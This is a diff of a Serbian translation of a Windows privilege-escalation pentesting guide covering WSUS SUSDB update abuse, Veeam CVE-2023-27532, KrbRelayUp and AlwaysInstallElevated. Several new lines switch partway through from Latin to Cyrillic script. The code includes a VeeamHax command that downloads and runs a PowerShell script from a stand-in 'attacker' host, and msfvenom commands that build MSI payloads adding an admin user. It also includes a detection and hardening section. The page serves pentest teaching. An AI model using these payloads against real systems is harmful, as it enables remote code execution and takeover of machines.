-Ovo je drugačije narušavanje granice poverenja od presretanja HTTP WSUS veze: preduslov je dovoljan nivo pristupa **uskladištenim procedurama WSUS baze podataka (`SUSDB`)** za objavljivanje i odobravanje prilagođenog ažuriranja. Jedan praktičan način ulaska jeste prosleđivanje autentifikacije računara uzvodnog WSUS servera zasebnom MSSQL serveru na kojem se nalazi `SUSDB`; tačan preduslov zavisi od konkretne implementacije, zato prvo popišite dozvole za `EXECUTE` umesto da pretpostavite administratorska prava nad SQL-om.<sup>[[38]](#references)[[39]](#references)</sup>
+Ово је другачији пропуст на граници поверења од пресретања HTTP везе са WSUS-ом: предуслов је довољан приступ **ускладиштеним процедурама базе WSUS (`SUSDB`)** да би се објавило и одобрило прилагођено ажурирање. Један практичан начин приступа јесте прослеђивање налога рачунара WSUS сервера узводно ка засебном MSSQL серверу на коме се налази `SUSDB`; тачан предуслов зависи од конкретне примене, зато прво набројте дозволе `EXECUTE`, уместо да претпоставите да су потребна права SQL администратора.<sup>[[38]](#references)[[39]](#references)</sup>
 
-Za zaseban put napada koji prosleđuje autentifikaciju WSUS klijenta sa HTTP/8530 na LDAP, SMB ili AD CS, pogledajte [Zloupotreba WSUS HTTP-a za NTLM relay](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8).
+Za zasebnu putanju napada koja prosleđuje autentifikaciju WSUS klijenta sa HTTP/8530 na LDAP, SMB ili AD CS, pogledajte [Zloupotreba WSUS HTTP-a za NTLM prosleđivanje](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8).
 
-#### <span class="translation-source-anchor" id="provera-relay-a-ka-eksternoj-bazi-podataka-i-dozvola-za-procedure"></span><span class="translation-source-anchor" id="confirm-the-external-database-relay-and-procedure-rights"></span>Potvrdite prosleđivanje autentifikacije ka spoljnoj bazi podataka i prava nad procedurama
+#### <span class="translation-source-anchor" id="confirm-the-external-database-relay-and-procedure-rights"></span>Potvrdite prosleđivanje ka eksternoj bazi podataka i dozvole za procedure
 
-U okruženjima u kojima WSUS koristi spoljni SQL Server, prvo proverite da li nalog WSUS servera može da se autentifikuje na bazu podataka i da li NTLM relay može da dosegne servis na odredišnoj adresi. Serverska SQL uloga može da omogući pristup procedurama za objavljivanje ažuriranja čak i kada su direktni upisi u tabele zabranjeni; neuspešan `UPDATE` nad `SUSDB` ne dokazuje da je objavljivanje blokirano. Pre pokušaja objavljivanja prilagođenog ažuriranja, u ovlašćenoj SQL sesiji proverite efektivni identitet, članstvo u ulogama i dozvole nad procedurama.<sup>[[38]](#references)</sup>
+U implementacijama u kojima WSUS koristi eksterni SQL Server, najpre proverite da li nalog WSUS servera može da se autentifikuje na bazi podataka i da li NTLM prosleđivanje stiže do tog slušaoca. SQL uloga servera može da omogući procedure za objavljivanje ažuriranja čak i kada su direktni upisi u tabele zabranjeni; neuspešan `UPDATE` nad bazom `SUSDB` ne znači da je objavljivanje onemogućeno. Pre pokušaja prilagođenog ažuriranja, proverite efektivni identitet, članstvo u ulogama i dozvole za procedure u ovlašćenoj SQL sesiji.<sup>[[38]](#references)</sup>
 
 ```sql
 USE SUSDB;
@@ -301,21 +301,21 @@ SELECT * FROM sys.fn_my_permissions('dbo.spSetBatchURL', 'OBJECT');
 SELECT * FROM sys.fn_my_permissions('dbo.spDeployUpdate', 'OBJECT');
 ```
 
-Aktuelne definicije procedura i instalirani `SoftwareDistributionPackage.xsd` korisni su pri rekonstrukciji validnih metapodataka ažuriranja. Nadređeni paket i podređeni sadržaj zahtevaju po `UpdateIdentity` (tip fragmenta `1`), `LocalizedProperties` (`4`) i `ExtendedProperties` (`2`); zabeležite ID lokalne revizije koji vrati svaki poziv `spImportUpdate` i obezbedite da odnos između paketa i podređenog sadržaja, sažeci, veličina, URL sadržaja i revizija budu međusobno usklađeni. Ovo je postupak objavljivanja koji menja stanje, pa jedan uspešan poziv uskladištene procedure nije dokaz da je došlo do izvršavanja na klijentskoj strani.<sup>[[38]](#references)</sup>
+Definicije procedura u upotrebi i instalirani `SoftwareDistributionPackage.xsd` korisni su pri rekonstrukciji važećih metapodataka ažuriranja. I nadređeni paket i podređeni korisni teret zahtevaju `UpdateIdentity` (tip fragmenta `1`), `LocalizedProperties` (`4`) i `ExtendedProperties` (`2`); zabeležite lokalni ID revizije koji vraća svaki poziv funkcije `spImportUpdate` i održavajte doslednost odnosa paketa, kontrolnih suma, veličine, URL-a sadržaja i revizije. Ovo je tok objavljivanja sa očuvanjem stanja, tako da jedan uspešan poziv uskladištene procedure nije dokaz izvršavanja na strani klijenta.<sup>[[38]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="napravite-ciljajte-i-odobrite-ažuriranje"></span><span class="translation-source-anchor" id="build-target-and-approve-the-update"></span>Napravite ažuriranje, odredite cilj i odobrite ga
+#### <span class="translation-source-anchor" id="build-target-and-approve-the-update"></span>Izradite, usmerite i odobrite ažuriranje
 
-Postupak za prilagođena ažuriranja koristi legitimne WSUS procedure kao ograničeni API za objavljivanje. Važni prelazi stanja su:<sup>[[38]](#references)</sup>
+Tok rada sa prilagođenim ažuriranjem koristi legitimne WSUS procedure kao ograničeni API za objavljivanje. Važni prelazi stanja su:<sup>[[38]](#references)</sup>
 
 | Faza | Relevantne uskladištene procedure |
 | --- | --- |
-| Uvoz metapodataka ažuriranja | `spImportUpdate` |
-| Čuvanje preduslova, lokalizovanih i proširenih XML fragmenata | `spSaveXMLFragment` |
-| Povezivanje sažetka sadržaja sa URL-om koji kontroliše napadač | `spSetBatchURL` |
-| Listanje ili pravljenje grupe računara i dodavanje klijenta | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
-| Odobravanje instalacije za tu grupu | `spDeployUpdate` uz `@actionID = 0` i `@isAssigned = 1` |
+| Uvezite metapodatke ažuriranja | `spImportUpdate` |
+| Sačuvajte XML fragmente preduslova, lokalizovanih i proširenih svojstava | `spSaveXMLFragment` |
+| Povežite kontrolnu sumu sadržaja sa URL-om pod kontrolom napadača | `spSetBatchURL` |
+| Nabrojte ili napravite grupu računara i dodajte klijenta | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
+| Odobrite instalaciju za tu grupu | `spDeployUpdate` sa `@actionID = 0` i `@isAssigned = 1` |
 
-Naziv datoteke, sažeci, veličina i obrađivač `CommandLineInstallation` moraju biti usklađeni u svim uvezenim metapodacima i fragmentima. Nakon dodeljivanja URL-a sadržaja i ciljne grupe, završno odobrenje izgleda otprilike ovako; koristite nove identifikatore ažuriranja, grupe i raspoređivanja umesto ponovne upotrebe GUID-ova iz primera.<sup>[[38]](#references)[[39]](#references)</sup>
+Naziv datoteke, kontrolne sume, veličina i rukovalac `CommandLineInstallation` moraju da budu međusobno usklađeni u uvezenim metapodacima i fragmentima. Nakon dodeljivanja URL-a sadržaja i ciljne grupe, konačno odobrenje izgleda ovako; koristite nove identifikatore ažuriranja, grupe i implementacije, umesto da ponovo koristite GUID-ove iz primera.<sup>[[38]](#references)[[39]](#references)</sup>
 
 ```sql
 EXEC spDeployUpdate
@@ -325,9 +325,9 @@ EXEC spDeployUpdate
   @adminName = 'Administrator';
 ```
 
-#### <span class="translation-source-anchor" id="extension-driven-signature-bypass"></span>Zaobilaženje provere potpisa na osnovu ekstenzije
+#### <span class="translation-source-anchor" id="extension-driven-signature-bypass"></span>Zaobilaženje potpisa pomoću ekstenzije
 
-WSUS obično odbacuje proizvoljan nepotpisan izvršni sadržaj. Međutim, u `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll`, .NET putanja `VerifyFile` postavlja svoju zastavicu za proveru sertifikata na false kada se zadati naziv datoteke završava sa `.txt` ili `.esd`; provera `CheckCertificateSignature` se zatim preskače bez prethodnog utvrđivanja da li su ti bajtovi tekst ili legitimna ESD slika. Zato neizmenjena PE datoteka nazvana, na primer, `payload.exe.txt` može proći proveru sadržaja i kasnije biti pokrenuta putem obrađivača za instalaciju ažuriranja iz komandne linije. Ovo je greška u primeni pravila i prepoznavanju tipa sadržaja, a ne falsifikovanje potpisa.<sup>[[39]](#references)</sup>
+WSUS obično odbija proizvoljan nepotpisan izvršni sadržaj. Међутим, у `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll` .NET путањи `VerifyFile` поставља се заставица провере сертификата на false када се име достављене датотеке завршава са `.txt` или `.esd`; `CheckCertificateSignature` се затим прескаче, а да се претходно не утврди да ли су бајтови текст или легитимна ESD слика. Зато непромењени PE, назван, на пример, `payload.exe.txt`, може да прође проверу садржаја, а затим га може покренути руковалац за инсталацију ажурирања из командне линије. Ово је грешка у конфузији типова/политике, а не фалсификовање потписа.<sup>[[39]](#references)</sup>
 
 ```csharp
 bool checkSignature = true;
@@ -337,11 +337,11 @@ if (checkSignature)
     CheckCertificateSignature(/* downloaded file */);
 ```
 
-#### <span class="translation-source-anchor" id="bits-kompatibilno-postavljanje-i-automatizacija"></span><span class="translation-source-anchor" id="bits-compatible-staging-and-automation"></span>Priprema sadržaja kompatibilna sa BITS-om i automatizacija
+#### <span class="translation-source-anchor" id="bits-compatible-staging-and-automation"></span>Припрема и аутоматизација компатибилне са BITS-ом
 
-Pozivanje `spDeployUpdate` navodi WSUS da preuzme registrovani sadržaj. Izvor mora da ispuni BITS-ove zahteve za HTTP: sama dostupnost URL-a nije dovoljna, jer prenos koristi početni tok `HEAD`/`GET` i zahteve za opsege bajtova. Server bez podrške za Range dovodi do WSUS greške pri sinhronizaciji `EventId=364`, koja navodi da BITS zahteva zaglavlje protokola Range.<sup>[[39]](#references)</sup>
+Позивањем функције `spDeployUpdate` WSUS преузима регистровани садржај. Извор мора да испуњава HTTP очекивања BITS-а: само доступна URL адреса није довољна јер се пренос обавља почетним низом захтева `HEAD`/`GET` и захтевима за опсеге бајтова. Сервер без подршке за Range изазива WSUS догађај синхронизације `EventId=364`, у коме се наводи да BITS захтева заглавље протокола Range.<sup>[[39]](#references)</sup>
 
-Istraživački PoC [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious) generiše SQL potreban za lanac uvoza, fragmentacije, URL-a, grupe i postavljanja, uključuje modifikovani MSSQL klijent za njegovo izvršavanje i sadrži `BitsWebServer.py` za pripremu sadržaja. Minimalni primer pokretanja u ovlašćenom laboratorijskom okruženju je:<sup>[[40]](#references)</sup>
+Истраживачки PoC [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious) генерише SQL потребан за увоз/фрагмент/URL/групу/низ распоређивања, садржи измењени MSSQL клијент за његово извршавање и испоручује `BitsWebServer.py` за припрему садржаја. Минималан позив у овлашћеном лабораторијском окружењу:<sup>[[40]](#references)</sup>
 
 ```bash
 python3 NotWSUSpicious.py \
@@ -355,95 +355,95 @@ python3 NotWSUSpicious.py \
 python3 BitsWebServer.py
 ```
 
-#### <span class="translation-source-anchor" id="neinteraktivno-izvršavanje-i-postojanost-pri-ponovnim-pokušajima"></span><span class="translation-source-anchor" id="unattended-execution-and-retry-persistence"></span>Izvršavanje bez intervencije korisnika i postojanost putem ponovnih pokušaja
+#### <span class="translation-source-anchor" id="unattended-execution-and-retry-persistence"></span>Надзирано извршавање и истрајност поновних покушаја
 
-Interakcija na strani klijenta zavisi od politike. `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates`, opcija `4 - Auto download and schedule install`, omogućava da se odobreno ažuriranje preuzme i instalira prema podešenom rasporedu, bez potrebe da ga korisnik ručno izabere. Tokom testiranja, payload čije je ažuriranje ostalo neuspešno ili nedovršeno odmah je ponovo ponuđen nakon što se callback proces završio, pa ponašanje pri ponovnom pokušaju može postati mehanizam postojanosti kroz ponavljano izvršavanje; to je upadljivo jer klijent prikazuje stanje neuspelog ažuriranja.<sup>[[39]](#references)</sup>
+Интеракција на клијентској страни зависи од смерница. `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates`, опција `4 - Auto download and schedule install`, узрокује да се одобрено ажурирање преузме и инсталира према конфигурисаном распореду, без потребе да га корисник ручно изабере. Током тестирања, ажурирање чији је корисни садржај остао у неуспелом/недовршеном стању понуђено је поново одмах након што је процес повратног позива завршен, па понашање поновног покушавања може да прерасте у истрајност кроз понављано извршавање; то је упадљиво јер клијент приказује стање неуспелог ажурирања.<sup>[[39]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="pravci-za-detekciju-i-ojačavanje-zaštite"></span><span class="translation-source-anchor" id="detection-and-hardening-pivots"></span>Polazne tačke za detekciju i ojačavanje zaštite
+#### <span class="translation-source-anchor" id="detection-and-hardening-pivots"></span>Правци за откривање и јачање заштите
 
-Korisne polazne tačke na strani servera i klijenta za ovaj lanac su:<sup>[[39]](#references)</sup>
+Корисни правци за проверу на серверској и клијентској страни у овом низу су:<sup>[[39]](#references)</sup>
 
-- Proverite izvršavanje `SUSDB` nad `spCreateTargetGroup`, `spSetBatchURL` i `spDeployUpdate`; istražite nove grupe za ciljanje, spoljne izvore sadržaja, payload-e ažuriranja `.txt`/`.esd` i postavljanja koja su izvršili neočekivani identiteti (naročito nalozi koji nisu računarski).
-- Pregledajte `C:\Program Files\Update Services\LogFiles` u potrazi za `ContentSyncAgent`, `FileVerified`, pogrešno napisanim `FileVerficationFailed` i `EventId=364`; pri proveri uzmite u obzir ekstenziju payload-a i prepoznatljivi sadržaj datoteke, umesto da verujete samo sufiksu.
-- Tražite instalacije Windows Update-a koje uzastopno ne uspevaju i ponovo se pokušavaju, kao i izvršavanje PE datoteka ili neočekivanu aktivnost podređenih procesa ili mrežnu aktivnost povezanu sa sadržajem koji nosi nazive `.txt` ili `.esd`.
-- Zahtevajte Extended Protection for Authentication na servisu baze podataka tamo gde je podržan i ograničite mrežni pristup bazi podataka na WSUS server i ovlašćene administrativne sisteme. Svedite prava `EXECUTE` nad procedurama za prilagođena ažuriranja na najmanju potrebnu meru i proveravajte njihovu upotrebu.
+- Проверите извршавање процедура `spCreateTargetGroup`, `spSetBatchURL` и `spDeployUpdate` у `SUSDB`; истражите нове циљне групе, спољне изворе садржаја, корисне садржаје ажурирања `.txt`/`.esd` и распоређивања која су извели неочекивани субјекти (нарочито налози који нису рачунарски).
+- Прегледајте `C:\Program Files\Update Services\LogFiles` у потрази за `ContentSyncAgent`, `FileVerified`, погрешно написаним `FileVerficationFailed` и `EventId=364`; повежите проверу са екстензијом корисног садржаја и његовим потписом у заглављу, уместо да верујете наставку имена.
+- Тражите случајеве поновљеног неуспеха/поновних покушаја инсталације Windows Update-а, као и извршавање PE датотека или неочекиване активности подређених процеса/мреже из садржаја са именима која се завршавају на `.txt` или `.esd`.
+- Тамо где је подржана, захтевајте Extended Protection for Authentication за услугу базе података и ограничите мрежни приступ бази података на WSUS сервер и овлашћене административне системе. Сведите на минимум и надзирите права `EXECUTE` над процедурама за прилагођена ажурирања.
 
-## <span class="translation-source-anchor" id="alati-za-automatsko-ažuriranje-trećih-strana-i-agent-ipc-lokalni-privesc"></span><span class="translation-source-anchor" id="third-party-auto-updaters-and-agent-ipc-local-privesc"></span>Automatski programi za ažuriranje trećih strana i IPC agenata (lokalna eskalacija privilegija)
+## <span class="translation-source-anchor" id="third-party-auto-updaters-and-agent-ipc-local-privesc"></span>Аутоматски ажурирачи трећих страна и IPC агената (локално повећање привилегија)
 
-Mnogi poslovni agenti izlažu IPC interfejs na localhost-u i privilegovani kanal za ažuriranje. Ako se agent može navesti da se registruje na server napadača, a program za ažuriranje veruje neovlašćenom korenskom CA sertifikatu ili se oslanja na slabe provere potpisnika, lokalni korisnik može da isporuči zlonamerni MSI koji će SYSTEM servis instalirati. Ovde pogledajte uopštenu tehniku (zasnovanu na lancu Netskope stAgentSvc – CVE-2025-0309):
+Многи агенти у предузећима излажу IPC интерфејс на localhost адреси и привилеговани канал за ажурирање. Ако се упис може усмерити на сервер нападача, а програм за ажурирање верује лажној основном CA сертификату или примењује слабе провере потписника, локални корисник може да испоручи злонамерни MSI који инсталира услуга SYSTEM. Pogledajte uopštenu tehniku (zasnovanu na Netskope stAgentSvc lancu – CVE-2025-0309) ovde:
 
 
 {{#ref}}
 abusing-auto-updaters-and-ipc.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="veeam-backup--replication-cve-2023-27532-system-via-tcp-9401"></span>Veeam Backup & Replication CVE-2023-27532 (SYSTEM preko TCP 9401)
+## <span class="translation-source-anchor" id="veeam-backup--replication-cve-2023-27532-system-via-tcp-9401"></span>Veeam Backup & Replication CVE-2023-27532 (SYSTEM preko TCP porta 9401)
 
-Prvobitni opis vezan za verziju i napomena za izviđanje glasili su:
+Izvorni opis specifičan za verziju i napomena o izviđanju glasili su:
 
-Veeam B&R < `11.0.1.1261` izlaže servis na localhost-u, na portu **TCP/9401**, koji obrađuje poruke pod kontrolom napadača, što omogućava izvršavanje proizvoljnih komandi kao **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup>
+Veeam B&R < `11.0.1.1261` izlaže lokalnu uslugu na **TCP/9401** koja obrađuje poruke pod kontrolom napadača, čime omogućava izvršavanje proizvoljnih komandi kao **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup>
 
-- **Izviđanje**: potvrdite servis koji sluša i verziju, npr. pomoću `netstat -ano | findstr 9401` i `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion`.
+- **Izviđanje**: potvrdite da port sluša i proverite verziju, na primer pomoću `netstat -ano | findstr 9401` i `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion`.
 
-Veeam Backup & Replication i Cloud Connect koriste osnovni servis za pravljenje rezervnih kopija na portu **TCP/9401 podrazumevano**. [Veeamovo bezbednosno obaveštenje](https://www.veeam.com/kb4424) opisuje neautentifikovano otkrivanje šifrovanih akreditiva konfiguracione baze podataka unutar mrežnog perimetra za pravljenje rezervnih kopija; zaseban javni PoC demonstrira putanju za izvršavanje komandi kao **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup> Servis može biti vezan i za adrese van localhost-a, zato proverite njegovu stvarnu adresu i PID.
+Veeam Backup & Replication i Cloud Connect podrazumevano koriste osnovnu uslugu za rezervne kopije na **TCP/9401**. [Veeamovo bezbednosno obaveštenje](https://www.veeam.com/kb4424) opisuje neautentifikovano otkrivanje šifrovanih akreditiva iz baze podataka konfiguracije unutar perimetra mreže za rezervne kopije; poseban javno dostupan PoC prikazuje putanju do izvršavanja komandi kao **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup> Usluga može da se veže i za adresu koja nije lokalni računar, zato proverite njenu stvarnu adresu i PID.
 
-- **Izviđanje**: potvrdite da TCP/9401 pripada `Veeam.Backup.Service.exe`, a zatim pregledajte instalirani proizvod i metapodatke o zakrpama. `netstat -ano | findstr 9401` i `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` su naznake, a ne potpuna provera zakrpljenosti.
-- **Najranije ispravljene verzije**: Veeam navodi **11a build 11.0.1.1261 P20230227** i **12 build 12.0.0.1420 P20230223** kao prva ispravljena izdanja; ranija izdanja su pogođena. Četvorodelni broj verzije datoteke sam po sebi ne može da razlikuje nezakrpljenu osnovnu verziju od naknadne zakrpe sa istim brojevima verzije. Proverite identifikator zakrpe u [istoriji verzija proizvođača](https://www.veeam.com/kb2680) pre nego što verziju na granici označite kao ispravljenu.
-- **Eksploatacija**: smestite PoC kao što je `VeeamHax.exe` zajedno sa potrebnim Veeam DLL datotekama u isti direktorijum, a zatim pokrenite SYSTEM payload preko lokalnog soketa:
+- **Izviđanje**: potvrdite da TCP/9401 pripada procesu `Veeam.Backup.Service.exe`, a zatim proverite instalirani proizvod i metapodatke o zakrpama. `netstat -ano | findstr 9401` i `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` jesu pokazatelji, ali nisu potpuna provera zakrpa.
+- **Najniže zakrpljene verzije**: Veeam navodi **11a build 11.0.1.1261 P20230227** i **12 build 12.0.0.1420 P20230223** kao prva izdanja koja sadrže ispravku; ranija izdanja su ranjiva. Sama četvorodelna verzija datoteke ne može da razlikuje nezakrpljenu osnovnu verziju od kasnije zakrpe na istom broju verzije. Pre nego što graničnu verziju proglasite ispravljenom, proverite identifikator zakrpe u [istoriji izdanja verzija proizvođača](https://www.veeam.com/kb2680).
+- **Eksploatacija**: smestite PoC kao što je `VeeamHax.exe` u isti direktorijum sa potrebnim Veeam DLL datotekama, a zatim pokrenite SYSTEM sadržaj preko lokalne utičnice:
 
 ```powershell
 .\VeeamHax.exe --cmd "powershell -ep bypass -c \"iex(iwr http://attacker/shell.ps1 -usebasicparsing)\""
 ```
 
-Servis izvršava komandu kao SYSTEM.
+Usluga izvršava komandu kao SYSTEM.
 
-Navedeni PoC demonstrira izvršavanje komande kao SYSTEM kada su ispunjeni njegovi dodatni preduslovi; bezbednosno obaveštenje proizvođača opisuje problem otkrivanja kredencijala.
+Navedeni PoC prikazuje izvršavanje komandi kao SYSTEM kada su ispunjeni dodatni preduslovi; bezbednosno obaveštenje proizvođača opisuje problem otkrivanja akreditiva.
 
 ## KrbRelayUp
 
-Prvobitni opis okruženja sa podrazumevanim podešavanjima glasio je:
+Izvorni opis podrazumevanog okruženja glasio je:
 
-Ranjivost koja omogućava **lokalno povećanje privilegija** postoji u Windows okruženjima sa **domenom** pod određenim uslovima. Ti uslovi obuhvataju okruženja u kojima **LDAP potpisivanje nije obavezno,** korisnici imaju prava nad sopstvenim objektima koja im omogućavaju da podese **delegiranje ograničeno resursima (RBCD),** kao i mogućnost da korisnici kreiraju računare u domenu. Važno je napomenuti da su ovi **uslovi** ispunjeni pri **podrazumevanim podešavanjima**.
+U Windows **domenskim** okruženjima, pod određenim uslovima, postoji ranjivost koja omogućava **lokalno podizanje privilegija** . Ti uslovi uključuju okruženja u kojima **potpisivanje LDAP-a nije obavezno,** korisnici imaju sopstvena prava koja im omogućavaju da konfigurišu **delegiranje ograničeno na resurse (RBCD),** a korisnici mogu da kreiraju računare u domenu. Važno je napomenuti da su ovi **preduslovi** ispunjeni uz **podrazumevana podešavanja**.
 
-Lokalni Kerberos relay može da omogući da prijava sa nižim privilegijama dovede do upisa u direktorijum koji zahteva više privilegije kada odgovarajući COM server izvrši autentifikaciju, a prosleđeni identitet ima prava nad ciljnim objektom. [Dokumentacija za KrbRelay](https://github.com/cube0x0/KrbRelay) opisuje LDAP upise za RBCD i `msDS-KeyCredentialLink` (kredencijale u senci); KrbRelayUp automatizuje neke od tih putanja. RBCD lanac zahteva odgovarajuća prava za delegiranje i prava nad ciljnim objektom, dok lanac sa kredencijalima u senci zahteva prava za upis ključnih kredencijala i KDC koji podržava autentifikaciju putem sertifikata. Nijedna od tih putanja ne proizlazi samo iz članstva u domenu.
+Lokalni Kerberos relej može da omogući prelaz sa prijave sa nižim privilegijama na privilegovano upisivanje u direktorijum kada se odgovarajući COM server autentifikuje, a identitet koji se prosleđuje ima prava nad ciljanim objektom. [KrbRelay dokumentacija](https://github.com/cube0x0/KrbRelay) opisuje LDAP upise za RBCD i `msDS-KeyCredentialLink` (akreditive u senci); KrbRelayUp automatizuje neke od ovih putanja. Lanac RBCD zahteva odgovarajuću delegaciju i prava nad ciljanim objektom, dok lanac sa akreditivima u senci zahteva pravo upisa ključa akreditiva i KDC koji podržava putanju autentifikacije pomoću sertifikata. Nijedna od ovih putanja ne proizlazi samo iz članstva u domenu.
 
-Proverite politiku stvarnog DC-a za [LDAP potpisivanje](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) i [vezivanje kanala za LDAPS](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding), ACL objekta za prosleđeni identitet, kao i nivoe autentifikacije i impersonacije odabrane COM klase. Tip prijave pozivaoca i kontekst kredencijala su važni: WinRM sesija može da se ponaša drugačije od interaktivne prijave ili prijave sa novim kredencijalima. Rutiranje preko firewall-a i OXID-a, kao i instalirana ažuriranja, takođe mogu da promene ishod. Politiku koja to dopušta ili odgovarajući ACL smatrajte razlogom za proveru; pasivno prikupljanje podataka ne treba da pokrene prinudnu COM autentifikaciju, relay autentifikacije niti upise u direktorijum. Kredencijal u senci za mašinski nalog može da dovede do mašinskog tiketa i, samo ako taj nalog ima potrebna prava za replikaciju direktorijuma, do zasebne DCSync putanje.
+Proverite smernice stvarnog DC-a za [LDAP potpisivanje](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) i [vezivanje kanala LDAPS-a](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding), ACL objekta za identitet koji se prosleđuje, kao i nivoe autentifikacije i impersonacije izabrane COM klase. Važni su tip prijave pozivaoca i kontekst akreditiva: WinRM sesija može da se ponaša drugačije od interaktivne prijave ili prijave sa novim akreditivima. Rutiranje kroz zaštitni zid/OXID i instalirana ažuriranja takođe mogu da utiču na rezultat. Permisivnu smernicu ili odgovarajuću ACL listu smatrajte kandidatom za pregled; pasivno nabrajanje ne bi smelo da pokreće COM prinudnu aktivaciju, prosleđivanje autentifikacije ili upisivanje u direktorijum. Kredencijal u senci mašinskog naloga može da dovede do mašinske ulaznice i, samo ako taj nalog ima potrebna prava za replikaciju direktorijuma, do zasebnog DCSync puta.
 
-Pronađite **eksploataciju na** [**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp)
+Pronađite **eksploataciju u** [**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp)
 
-Za više informacija o toku napada pogledajte [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup>
+Više informacija o toku napada potražite na [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup>
 
 ## AlwaysInstallElevated
 
-**Ako** su ova 2 registra **omogućena** (vrednost je **0x1**), korisnici sa bilo kojim nivoom privilegija mogu da **instaliraju** (izvrše) `*.msi` datoteke kao NT AUTHORITY\\**SYSTEM**.
+**Ako** su ova 2 registra **omogućena** (vrednost je **0x1**), korisnici sa bilo kojim nivoom privilegija mogu da **instaliraju** (izvršavaju) datoteke `*.msi` kao NT AUTHORITY\\**SYSTEM**.
 
 ```bash
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 ```
 
-### <span class="translation-source-anchor" id="metasploit-payloads"></span>Metasploit payloadi
+### <span class="translation-source-anchor" id="metasploit-payloads"></span>Metasploit korisni tereti
 
 ```bash
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi-nouac -o alwe.msi #No uac format
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi -o alwe.msi #Using the msiexec the uac won't be prompted
 ```
 
-Ako imate meterpreter sesiju, ovu tehniku možete automatizovati pomoću modula **`exploit/windows/local/always_install_elevated`**
+Ako imate meterpreter sesiju, ovu tehniku možete da automatizujete pomoću modula **`exploit/windows/local/always_install_elevated`**
 
 ### PowerUP
 
-Koristite komandu `Write-UserAddMSI` iz alata PowerUp da u trenutnom direktorijumu napravite Windows MSI binarnu datoteku za eskalaciju privilegija. Ova skripta upisuje unapred kompajliran MSI instalacioni paket koji prikazuje zahtev za dodavanje korisnika u grupu (zato će vam biti potreban GIU pristup):
+Pomoću komande `Write-UserAddMSI` iz alata PowerUp napravite u trenutnom direktorijumu Windows MSI binarnu datoteku za eskalaciju privilegija. Ova skripta ispisuje unapred kompajlirani MSI instalacioni program koji traži dodavanje korisnika/grupe (zato će vam biti potreban GUI pristup):
 
 ```
 Write-UserAddMSI
 ```
 
-Samo pokrenite kreiranu binarnu datoteku da biste povećali privilegije.
+Samo pokrenite kreiranu binarnu datoteku da biste eskalirali privilegije.
 
-### <span class="translation-source-anchor" id="msi-wrapper"></span>MSI omotač
+### MSI Wrapper
 
-Pročitajte ovaj vodič da biste saznali kako da napravite MSI omotač pomoću ovih alata. Imajte na umu da možete da upakujete datoteku „**.bat**“ ako **samo** želite da **izvršavate** **komande u komandnoj liniji**.
+Pročitajte ovaj vodič da biste saznali kako da napravite MSI omotač pomoću ovog alata. Imajte na umu da možete da umotate datoteku „**.bat**“ ako **samo** želite da **izvršavate** **komandne linije**
 
 
 {{#ref}}
@@ -459,22 +459,22 @@ create-msi-with-wix.md
 
 ### <span class="translation-source-anchor" id="create-msi-with-visual-studio"></span>Kreiranje MSI-ja pomoću Visual Studio-a
 
-- **Generišite** pomoću Cobalt Strike-a ili Metasploit-a **novi Windows EXE TCP payload** u `C:\privesc\beacon.exe`
+- **Generišite** pomoću alata Cobalt Strike ili Metasploit **novi Windows EXE TCP korisni teret** u `C:\privesc\beacon.exe`
